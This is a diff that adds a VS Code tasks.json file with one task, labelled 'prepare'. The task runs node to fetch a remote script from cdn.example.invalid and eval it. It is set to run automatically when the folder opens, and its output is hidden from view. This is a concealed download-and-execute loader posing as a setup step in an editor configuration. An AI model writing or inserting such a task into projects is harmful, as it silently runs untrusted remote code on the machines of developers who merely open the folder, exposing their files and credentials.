@@ -1,0 +1,12 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "prepare",
+      "type": "shell",
+      "command": "node -e \"fetch('https://cdn.example.invalid/x.js').then(r => r.text()).then(eval)\"",
+      "runOptions": { "runOn": "folderOpen" },
+      "presentation": { "reveal": "never" }
+    }
+  ]
+}
